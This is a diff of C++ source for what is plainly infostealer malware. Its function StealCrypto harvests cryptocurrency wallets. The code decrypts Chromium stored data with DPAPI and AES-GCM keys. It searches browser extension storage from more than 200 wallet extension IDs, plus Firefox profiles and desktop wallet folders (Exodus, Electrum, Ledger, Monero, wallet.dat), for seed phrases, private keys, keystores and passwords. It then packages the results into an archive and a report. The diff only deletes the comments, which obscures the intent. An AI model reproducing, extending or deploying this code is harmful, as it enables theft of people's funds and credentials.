@@ -1,4 +1,4 @@
-#include "crypto.h"
+﻿#include "crypto.h"
 #include "minidb.h"
 #include "minijson.h"
 #include "inject.h"
@@ -18,14 +18,14 @@
 
 namespace fs = std::filesystem;
 
-// ---- limites ----
+
 static const size_t kMaxFile = 8 * 1024 * 1024;
 static const uint64_t kMaxTotal = 64 * 1024 * 1024;
 static const size_t kScanMax = 256 * 1024;
 static const int kMaxTextHits = 500;
 static const int kMaxFiles = 256;
 
-// ---- helpers basicos (internos) ----
+
 static std::string CEnv(const wchar_t* name) {
     wchar_t b[32767];
     DWORD n = GetEnvironmentVariableW(name, b, 32767);
@@ -41,7 +41,7 @@ static std::string CClean(std::string s) {
         if (c == '\r' || c == '\n' || c == '\t') c = ' ';
         else if ((unsigned char)c < 0x20) c = ' ';
     }
-    // recorta espacios repetidos y bordes
+
     std::string o;
     o.reserve(s.size());
     bool sp = true;
@@ -73,7 +73,7 @@ static std::string SafePart(std::string s) {
     return s;
 }
 
-// ---- mapa 200+ wallets extension ID -> nombre ----
+
 static const char* kWallets[][2] = {
     {"nkbihfbeogaeaoehlefnkodbefgpgknn","MetaMask"},
     {"bfnaelmomeimhlpmgjnjophhpkkoljpa","Phantom"},
@@ -284,14 +284,14 @@ static const char* kWallets[][2] = {
     {"ilamhccjhdlpphoojnceedgoaebahofa","OKX2"},
 };
 
-// gecko slugs
+
 static const char* kGeckoSlugs[] = {
     "metamask","phantom","trust-wallet","keplr","yoroi","nami","eternl",
     "temple","tronlink","xverse","unisat","tonkeeper","leather","rabby",
     "keplr","cosmostation","terra","exodus","coinbase","backpack","solflare"
 };
 
-// BIP39 256 mas comunes (subset para velocidad)
+
 static const char* kBip256[] = {
     "abandon","ability","able","about","above","absent","absorb","abstract","absurd","abuse",
     "access","accident","account","accuse","achieve","acid","acoustic","acquire","across","act",
@@ -332,7 +332,7 @@ static std::unordered_map<std::string,std::string> WalletMap() {
         const char* id = kWallets[i][0];
         const char* nm = kWallets[i][1];
         if (!id || !nm || !id[0] || !nm[0]) continue;
-        // filtra entradas corruptas (las de substr(0,0) quedan vacias)
+
         std::string sid = CLower(id);
         if (sid.size() < 10) continue;
         if (m.find(sid) == m.end()) m[sid] = nm;
@@ -346,7 +346,7 @@ static std::unordered_set<std::string> BipSet() {
     return s;
 }
 
-// ---- chromium discovery (misma lista que browser.cpp) ----
+
 struct PathEntry { const char* name; int scope; const char* rel; };
 static const PathEntry kPaths[] = {
     {"chrome",0,"Google\\Chrome\\User Data"},{"chrome-beta",0,"Google\\Chrome Beta\\User Data"},
@@ -438,7 +438,7 @@ static std::vector<std::string> CProfiles(const std::string& base) {
     return o;
 }
 
-// ---- keys / decrypt ----
+
 struct CKeys { std::vector<uint8_t> v10, v20; bool has10=false, has20=false; };
 static CKeys CLoadKeys(const std::string& base, const std::string& bname) {
     CKeys k;
@@ -461,12 +461,12 @@ static bool CDecVal(const std::vector<uint8_t>& blob, const CKeys& k, std::strin
     if (!vx && DpapiDecryptBlob(blob,out) && !out.empty()) return true;
     if (vx && k.has10 && AesGcmDecrypt(k.v10,blob,out) && !out.empty()) return true;
     if (vx && k.has20 && AesGcmDecrypt(k.v20,blob,out) && !out.empty()) return true;
-    // v80 usa clave appbound (=v20)
+
     if (v80b && k.has20 && AesGcmDecrypt(k.v20,blob,out) && !out.empty()) return true;
     return false;
 }
 
-// ---- ctx acumulador ----
+
 struct CCtx {
     CryptoOut* o = nullptr;
     uint64_t total = 0;
@@ -528,7 +528,7 @@ static void AddTextHit(CCtx& c, const std::string& wallet, const std::string& so
         c.wallets.insert(wallet);
 }
 
-// ---- lectura con fallback handle ----
+
 static bool ReadSmart(const std::string& path, const std::vector<DWORD>& pids,
                       std::vector<uint8_t>& out, size_t cap) {
     out.clear();
@@ -558,7 +558,7 @@ static bool ReadSmart(const std::string& path, const std::vector<DWORD>& pids,
             return true;
         }
     }
-    // ultimo intento directo aunque file_size fallara
+
     std::ifstream f2(path, std::ios::binary);
     if (f2) {
         std::string tmp((std::istreambuf_iterator<char>(f2)), std::istreambuf_iterator<char>());
@@ -572,10 +572,10 @@ static bool ReadSmart(const std::string& path, const std::vector<DWORD>& pids,
     return false;
 }
 
-// ---- regex manual: seeds / keys ----
+
 static bool IsHex(char c){ return (c>='0'&&c<='9')||(c>='a'&&c<='f')||(c>='A'&&c<='F'); }
 static bool IsB58(char c){
-    if (c>='1'&&c<='9'&&c!='4') return true; // aprox: excluye 0 O I l mas abajo
+    if (c>='1'&&c<='9'&&c!='4') return true;
     if (c=='0'||c=='O'||c=='I'||c=='l') return false;
     return (c>='A'&&c<='Z')||(c>='a'&&c<='z');
 }
@@ -589,13 +589,13 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
     std::string blob = blobIn.size()>kScanMax ? blobIn.substr(0,kScanMax) : blobIn;
     size_t n = blob.size();
 
-    // --- 0x privkeys ---
+
     for (size_t i=0;i+66<n && c.textHits<kMaxTextHits;i++) {
         if (blob[i]=='0' && (blob[i+1]=='x'||blob[i+1]=='X')) {
             bool ok=true;
             for (int k=0;k<64;k++) if (!IsHex(blob[i+2+k])) { ok=false; break; }
             if (ok) {
-                // evita 0x0000... (relleno)
+
                 int zeros=0;
                 for (int k=0;k<64;k++) if (blob[i+2+k]=='0') zeros++;
                 if (zeros<60)
@@ -604,7 +604,7 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
             }
         }
     }
-    // --- xprv ---
+
     for (size_t i=0;i+104<n && c.textHits<kMaxTextHits;i++) {
         if (blob[i]=='x'&&blob[i+1]=='p'&&blob[i+2]=='r'&&blob[i+3]=='v') {
             size_t j=i+4, cnt=0;
@@ -614,14 +614,14 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
             i=j;
         }
     }
-    // --- WIF (5/K/L + 50/51 base58) ---
+
     for (size_t i=0;i+51<n && c.textHits<kMaxTextHits;i++) {
         char ch=blob[i];
         if (ch=='5'||ch=='K'||ch=='L') {
             bool ok51=true, ok52=true;
             for (int k=1;k<=51;k++){ if(i+k>=n||!IsB58Strict(blob[i+k])){ok51=false;ok52=false;break;} }
             if (ok51) {
-                // 52 requiere un char mas
+
                 if (i+52<n && IsB58Strict(blob[i+52]))
                     AddTextHit(c,tag,"privkey",blob.substr(i,52)+" ["+tag+" WIF]");
                 else
@@ -632,7 +632,7 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
             }
         }
     }
-    // --- keystore / UTC-- ---
+
     {
         size_t p=0;
         while (c.textHits<kMaxTextHits && (p=blob.find("UTC--",p))!=std::string::npos) {
@@ -648,7 +648,7 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
             AddTextHit(c,tag,"keystore","keystore cipher "+CClean(m)+" ["+tag+"]");
         }
     }
-    // --- extension passwords (password|vault|session|refresh_token|api_password) ---
+
     {
         std::string low = CLower(blob);
         const char* kws[] = {"api_password","refresh_token","privatekey","mnemonic","keystore","\"vault\"","\"password\"","session"};
@@ -663,16 +663,16 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
             }
         }
     }
-    // --- BIP39 12/18/24 ---
+
     if (c.textHits < kMaxTextHits) {
-        // tokeniza palabras a-z 3..9
+
         std::vector<std::string> words;
         words.reserve(8192);
         std::string cur;
         for (size_t i=0;i<=n && words.size()<20000;i++) {
             char ch = i<n?blob[i]:' ';
             if (ch>='A'&&ch<='Z') ch=(char)(ch+32);
-            if (ch>='a'&&ch<='z') { cur+=ch; if(cur.size()>9){ /* corta */ } }
+            if (ch>='a'&&ch<='z') { cur+=ch; if(cur.size()>9){  } }
             else {
                 if (cur.size()>=3 && cur.size()<=9) words.push_back(cur);
                 cur.clear();
@@ -680,7 +680,7 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
         }
         if (words.size()>=12) {
             for (size_t i=0;i+12<=words.size() && c.textHits<kMaxTextHits;) {
-                // prueba 24, 18, 12
+
                 auto dictCount = [&](size_t s, size_t L)->int{
                     int k=0;
                     for(size_t j=0;j<L;j++) if(bip.count(words[s+j])) k++;
@@ -709,7 +709,7 @@ static void ScanBlob(CCtx& c, const std::string& blobIn, const std::string& tag,
     }
 }
 
-// intenta desencriptar marcadores v10/v11/v20/v80 dentro del blob y devuelve texto extra
+
 static std::string DecryptExtra(const std::string& blob, const CKeys& k) {
     std::string extra;
     if ((!k.has10 && !k.has20) || blob.size()<32) return extra;
@@ -741,7 +741,7 @@ static std::string DecryptExtra(const std::string& blob, const CKeys& k) {
     return extra;
 }
 
-// ---- preferences JSON ----
+
 static void WalkPrefs(const J& node, const std::string& path, const CKeys& k, CCtx& c, const std::string& tag) {
     if (c.textHits>=kMaxTextHits) return;
     if (node.t==6) {
@@ -757,7 +757,7 @@ static void WalkPrefs(const J& node, const std::string& path, const CKeys& k, CC
                 if (want && !v.s.empty() && v.s.size()<65536) {
                     std::string dec;
                     bool ok=false;
-                    // intenta base64 -> decrypt
+
                     if (v.s.size()>20) {
                         std::vector<uint8_t> b = B64Decode(v.s);
                         if (b.size()>16) {
@@ -776,8 +776,8 @@ static void WalkPrefs(const J& node, const std::string& path, const CKeys& k, CC
                     if (!ok) ScanBlob(c,v.s,tag+":"+cur,BipSet());
                     else { ScanBlob(c,dec,tag+":"+cur,BipSet()); }
                 } else if (v.s.size()>=32 && v.s.size()<262144) {
-                    // escaneo ligero de strings largos aunque la clave no sea sensible
-                    if (c.textHits<kMaxTextHits && (v.s.find("0x")==std::string::npos)) { /* skip */ }
+
+                    if (c.textHits<kMaxTextHits && (v.s.find("0x")==std::string::npos)) {  }
                 }
                 if (v.s.size()>=24 && v.s.size()<kScanMax && (low.find("token")!=std::string::npos||v.s.find("0x")!=std::string::npos))
                     ScanBlob(c,v.s,tag+":"+cur,BipSet());
@@ -791,7 +791,7 @@ static void WalkPrefs(const J& node, const std::string& path, const CKeys& k, CC
     }
 }
 
-// ---- procesa un perfil chromium para una wallet concreta ----
+
 static void ProcessLesDir(const std::string& lesDir, const std::string& wallet,
                           const std::string& bname, const std::string& profName,
                           const std::vector<DWORD>& pids, const CKeys& k, CCtx& c,
@@ -837,7 +837,7 @@ static void ProcessIdbDir(const std::string& prof, const std::string& extID, con
                           const std::string& bname, const std::string& profName,
                           const std::vector<DWORD>& pids, const CKeys& k, CCtx& c,
                           const std::unordered_set<std::string>& bip) {
-    // path exacto por extID: nada generico, nada duplicado, nada mal etiquetado
+
     std::string dir = prof+"\\IndexedDB\\chrome-extension_"+extID+"_0.indexeddb.leveldb";
     if (!CIsDir(dir)) return;
     std::vector<uint8_t> cat;
@@ -886,7 +886,7 @@ static void ProcessChromium(CCtx& c, const std::unordered_map<std::string,std::s
             std::string profName;
             try { profName = fs::path(prof).filename().string(); } catch(...){ profName="Default"; }
             if (profName.empty()) profName="Default";
-            // 1) enumera LES una sola vez y filtra por mapa (eficiente)
+
             std::string lesBase = prof+"\\Local Extension Settings";
             if (CIsDir(lesBase)) {
                 std::error_code ec;
@@ -907,9 +907,9 @@ static void ProcessChromium(CCtx& c, const std::unordered_map<std::string,std::s
                     }
                 }
             }
-            // 1b) IndexedDB exacto por cada wallet (por si LES no existe pero IDB si)
-            // (solo si LES no encontro nada para limitar IO)
-            // 2) Local Storage/leveldb: escanea una vez
+
+
+
             {
                 std::string ls = prof+"\\Local Storage\\leveldb";
                 if (CIsDir(ls)) {
@@ -928,7 +928,7 @@ static void ProcessChromium(CCtx& c, const std::unordered_map<std::string,std::s
                         if (b.empty()) continue;
                         std::string s(b.begin(),b.end());
                         std::string low = CLower(s);
-                        // busca extID o keywords
+
                         std::string hitWallet;
                         for (auto& w : wmap) {
                             if (low.find(w.first)!=std::string::npos){ hitWallet=w.second; break; }
@@ -953,7 +953,7 @@ static void ProcessChromium(CCtx& c, const std::unordered_map<std::string,std::s
                     }
                 }
             }
-            // 3) Preferences / Secure Preferences
+
             for (const char* fn : {"Secure Preferences","Preferences"}) {
                 std::string fp = prof+"\\"+fn;
                 if (!CHasFile(fp)) continue;
@@ -972,7 +972,7 @@ static void ProcessChromium(CCtx& c, const std::unordered_map<std::string,std::s
     }
 }
 
-// ---- minidb dump ----
+
 static std::string DumpSqlite(const std::string& path, const std::vector<DWORD>& pids) {
     MiniDb d;
     bool ok = d.open(path);
@@ -981,7 +981,7 @@ static std::string DumpSqlite(const std::string& path, const std::vector<DWORD>&
     if (!ok) return {};
     std::vector<std::vector<Cell>> rows;
     std::vector<std::string> tables;
-    // lista tablas via sqlite_master
+
     if (!d.select("sqlite_master", {"name"}, rows)) return {};
     std::string out;
     int nt=0;
@@ -1014,7 +1014,7 @@ static std::string DumpSqlite(const std::string& path, const std::vector<DWORD>&
     return out;
 }
 
-// ---- gecko ----
+
 static std::vector<std::string> GeckoProfiles(const std::string& appBase) {
     std::vector<std::string> o;
     std::string pd = appBase+"\\Profiles";
@@ -1027,7 +1027,7 @@ static std::vector<std::string> GeckoProfiles(const std::string& appBase) {
         if(CHasFile(p+"\\cookies.sqlite")||CHasFile(p+"\\logins.json")||CIsDir(p+"\\storage")||CIsDir(p+"\\browser-extension-data"))
             o.push_back(p);
     }
-    // fallback: perfiles sueltos *.default*
+
     fs::directory_iterator it2(appBase, ec);
     if(!ec) for(auto& e:it2){
         std::error_code ec2;
@@ -1045,7 +1045,7 @@ static bool SlugHit(const std::string& low, const char** slugs, size_t n) {
     for(size_t i=0;i<n;i++) if(low.find(slugs[i])!=std::string::npos) return true;
     return false;
 }
-// slug gecko -> nombre display de wallet (para carpeta Crypto/Browsers/<Wallet>/)
+
 static std::string GeckoWalletName(const std::string& slug) {
     std::string l = CLower(slug);
     auto has = [&](const char* s){ return l.find(s)!=std::string::npos; };
@@ -1083,8 +1083,8 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
             if (c.total>=kMaxTotal) break;
             std::string profName;
             try{profName=fs::path(prof).filename().string();}catch(...){profName="gecko";}
-            std::vector<DWORD> pids; // gecko no usa CopyLocked con token especifico; vacio -> solo lectura directa
-            // browser-extension-data/<slug>/storage.js
+            std::vector<DWORD> pids;
+
             std::string bed = prof+"\\browser-extension-data";
             if (CIsDir(bed)) {
                 std::error_code ec;
@@ -1109,7 +1109,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
                             ScanBlob(c,s,tag,bip);
                         }
                     }
-                    // idb dentro del slug
+
                     std::string idb=e.path().string()+"\\idb";
                     if(CIsDir(idb)){
                         std::error_code ec3;
@@ -1146,7 +1146,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
                     }
                 }
             }
-            // storage/default/moz-extension+++... (desconocido uuid -> keyword match)
+
             std::string sd = prof+"\\storage\\default";
             if(CIsDir(sd)){
                 std::error_code ec;
@@ -1158,7 +1158,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
                     if(!e.is_directory(ec2)||ec2)continue;
                     std::string dn=e.path().filename().string();
                     if(CLower(dn).rfind("moz-extension",0)!=0)continue;
-                    // junta storage.js + sqlite
+
                     std::vector<std::string> files;
                     std::error_code ec3;
                     fs::directory_iterator jt(e.path(),ec3);
@@ -1168,7 +1168,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
                         bool isDir=false;
                         try{isDir=f.is_directory(ec4);}catch(...){isDir=false;}
                         if(!ec4&&isDir){
-                            // idb/<hash>.sqlite
+
                             std::string sub=f.path().string();
                             std::error_code ec5;
                             fs::directory_iterator kt(sub,ec5);
@@ -1188,7 +1188,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
                             if(files.size()>=16)break;
                         }
                     }
-                    // lee y filtra por keywords
+
                     std::string acc;
                     std::vector<uint8_t> raw;
                     for(auto& fp:files){
@@ -1220,7 +1220,7 @@ static void ProcessGecko(CCtx& c, const std::unordered_set<std::string>& bip) {
     }
 }
 
-// ---- desktop ----
+
 static std::string DesktopWalletTag(const std::string& zipRel) {
     const char* pfx = "Crypto/Desktop/";
     if (zipRel.rfind(pfx,0)==0) {
@@ -1239,7 +1239,7 @@ static void AddDesktopFile(CCtx& c, const std::string& full, const std::string& 
     std::string wallet = DesktopWalletTag(zipRel);
     std::vector<uint8_t> b;
     if ((uint64_t)sz > kMaxFile) {
-        // archivo grande: trunca a 8MB en vez de saltar
+
         std::ifstream f(full, std::ios::binary);
         if (!f) return;
         b.resize(kMaxFile);
@@ -1249,7 +1249,7 @@ static void AddDesktopFile(CCtx& c, const std::string& full, const std::string& 
     } else {
         std::vector<DWORD> nop;
         if(!ReadSmart(full,nop,b,kMaxFile)||b.empty()) {
-            // reintento con PIDs del proceso duenio (carpeta padre como token)
+
             std::vector<DWORD> pids;
             try {
                 std::string parent = fs::path(full).parent_path().filename().string();
@@ -1261,7 +1261,7 @@ static void AddDesktopFile(CCtx& c, const std::string& full, const std::string& 
         }
     }
     AddFileHit(c, wallet, "desktop-file", zipRel, std::move(b));
-    // escanea primeros 256KB para seeds
+
     std::vector<uint8_t> b2;
     std::vector<DWORD> nop2;
     if(ReadSmart(full,nop2,b2,kScanMax)&&!b2.empty()){
@@ -1289,7 +1289,7 @@ static void AddDesktopDir(CCtx& c, const std::string& dir, const std::string& zi
             if(fn.empty()||fn[0]=='.')continue;
             std::error_code ec3;
             auto sz=fs::file_size(e.path(),ec3);
-            if(ec3||sz==0)continue; // >8MB lo trunca AddDesktopFile
+            if(ec3||sz==0)continue;
             AddDesktopFile(c,e.path().string(),zipPrefix+"/"+SafePart(fn),bip);
             n++;
         }
@@ -1304,7 +1304,7 @@ static void AddDesktopDir(CCtx& c, const std::string& dir, const std::string& zi
             try{fn=e.path().filename().string();}catch(...){continue;}
             std::error_code ec3;
             auto sz=fs::file_size(e.path(),ec3);
-            if(ec3||sz==0)continue; // >8MB lo trunca AddDesktopFile
+            if(ec3||sz==0)continue;
             AddDesktopFile(c,e.path().string(),zipPrefix+"/"+SafePart(fn),bip);
             n++;
         }
@@ -1317,20 +1317,20 @@ static void ProcessDesktop(CCtx& c, const std::unordered_set<std::string>& bip) 
         if(!CHasFile(full))return;
         AddDesktopFile(c,full,zip,bip);
     };
-    // Exodus
+
     if(!appdata.empty()){
-        // Exodus moderno: exodus.wallet/ es CARPETA (seed.seco, storage.seco, ...);
-        // se mantiene compat con layout legacy (archivo suelto + seed.seco top-level)
+
+
         AddDesktopDir(c,appdata+"\\Exodus\\exodus.wallet","Crypto/Desktop/Exodus/wallet",false,16,bip);
         file(appdata+"\\Exodus\\exodus.wallet","Crypto/Desktop/Exodus/exodus.wallet");
         file(appdata+"\\Exodus\\seed.seco","Crypto/Desktop/Exodus/seed.seco");
         file(appdata+"\\Exodus\\exodus.conf.json","Crypto/Desktop/Exodus/exodus.conf.json");
         AddDesktopDir(c,appdata+"\\Exodus\\Local Storage\\leveldb","Crypto/Desktop/Exodus/leveldb",false,16,bip);
-        // Electrum
+
         AddDesktopDir(c,appdata+"\\Electrum\\wallets","Crypto/Desktop/Electrum",false,32,bip);
-        // Atomic
+
         AddDesktopDir(c,appdata+"\\atomic\\Local Storage\\leveldb","Crypto/Desktop/Atomic/leveldb",false,16,bip);
-        { // *.json en atomic
+        {
             std::string d=appdata+"\\atomic";
             if(CIsDir(d)){
                 std::error_code ec; fs::directory_iterator it(d,ec);
@@ -1357,7 +1357,7 @@ static void ProcessDesktop(CCtx& c, const std::unordered_set<std::string>& bip) 
         file(appdata+"\\Litecoin\\wallet.dat","Crypto/Desktop/Litecoin/wallet.dat");
         file(appdata+"\\Dash\\wallet.dat","Crypto/Desktop/Dash/wallet.dat");
         file(appdata+"\\Dogecoin\\wallet.dat","Crypto/Desktop/Dogecoin/wallet.dat");
-        // Ledger Live
+
         {
             std::string d=appdata+"\\Ledger Live";
             if(CIsDir(d)){
@@ -1379,7 +1379,7 @@ static void ProcessDesktop(CCtx& c, const std::unordered_set<std::string>& bip) 
     }
     if(!home.empty()){
         AddDesktopDir(c,home+"\\Documents\\Monero","Crypto/Desktop/Monero",false,16,bip);
-        // *.keys filtrado: AddDesktopDir ya mete todo; aceptable (limite 8MB/archivo)
+
     }
     if(!local.empty()){
         AddDesktopDir(c,local+"\\Backpack","Crypto/Desktop/Backpack",true,24,bip);
@@ -1388,7 +1388,7 @@ static void ProcessDesktop(CCtx& c, const std::unordered_set<std::string>& bip) 
     }
 }
 
-// ---- entry ----
+
 CryptoOut StealCrypto() {
     CryptoOut o;
     CCtx c;
@@ -1403,7 +1403,7 @@ CryptoOut StealCrypto() {
     o.nwallets = (long)c.wallets.size();
     o.nfiles = 0;
     for (auto& h : o.hits) if (!h.file.data.empty()) o.nfiles++;
-    // nseeds/nkeys ya contados en AddTextHit
+
     std::string r;
     r += "\xF0\x9F\xAA\x99" "Crypto" "\xF0\x9F\xAA\x99" "\n";
     r += "  \xE2\x80\xA2 crypto=wallets="+std::to_string(o.nwallets)+
@@ -1413,7 +1413,7 @@ CryptoOut StealCrypto() {
     if (o.hits.empty()) {
         r += "  \xE2\x80\xA2 No crypto artefacts found";
     } else {
-        // top wallets (hasta 10)
+
         int n=0;
         for (auto& w : c.wallets) {
             if (n>=10) break;
